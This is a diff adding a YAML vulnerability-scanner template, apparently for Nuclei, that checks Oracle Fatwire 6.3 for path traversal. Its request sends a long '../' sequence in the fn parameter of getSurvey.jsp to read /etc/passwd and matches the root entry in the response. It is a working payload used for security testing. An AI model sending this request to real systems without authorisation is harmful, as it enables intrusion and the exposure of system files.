@@ -1,0 +1,27 @@
+id: oracle-fatwire-lfi
+info:
+  name: Oracle Fatwire 6.3 - Path Traversal
+  severity: high
+  tags:
+  - lfi
+  - oracle
+  - fatwire
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/cs/career/getSurvey.jsp?fn=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - oracle
